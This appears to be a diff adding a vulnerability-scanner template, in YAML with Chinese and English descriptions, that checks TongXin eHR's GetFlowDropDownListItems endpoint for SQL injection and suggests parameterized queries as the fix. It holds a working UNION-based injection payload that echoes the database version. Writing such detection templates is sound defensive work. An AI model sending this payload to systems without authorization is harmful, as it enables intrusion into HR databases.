@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-tongxin-getflow-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Common/GetFlowDropDownListItems
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=utf-8'
+    PostData: 'FixedFormCode=1%27%20UNION%20ALL%20SELECT%20NULL%2C@@VERSION--'
+    AdditionalParams: ''
+    Remark: FixedFormCode 参数 UNION 注入带出 @@VERSION 数据库版本
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: Microsoft SQL Server
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: 同鑫eHR
+Lang: []
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 同鑫 eHR GetFlowDropDownListItems SQL 注入（版本回显验证）
+    Description: |
+      同鑫 eHR 人力资源管理系统 /Common/GetFlowDropDownListItems 接口的 FixedFormCode 参数
+      未做参数化处理，可 UNION 注入带出 @@VERSION 数据库版本信息。
+      判定依据（版本回显）：注入成功时响应包含 @@VERSION 的版本串（MSSQL 部署含
+      Microsoft SQL Server 字样），正常下拉数据不会包含该串。误报率中等。
+      已知边界：主要覆盖 MSSQL 部署（判定串取自 MSSQL 版本特征）；MySQL 部署会漏报。
+    Solution: |
+      对 FixedFormCode 参数使用预编译参数化查询；接口加鉴权。
+  en:
+    Name: TongXin eHR GetFlowDropDownListItems SQL Injection (Version Echo Verify)
+    Description: |
+      The FixedFormCode parameter of TongXin eHR /Common/GetFlowDropDownListItems is not
+      parameterized, allowing UNION injection to exfiltrate @@VERSION.
+      Detection (version echo): a successful injection returns the @@VERSION string (containing
+      Microsoft SQL Server on MSSQL), which normal dropdown data never includes. Moderate
+      confidence.
+      Known limits: mainly covers MSSQL deployments; MySQL targets may not be detected.
+    Solution: |
+      Parameterize FixedFormCode; add authentication to the endpoint.
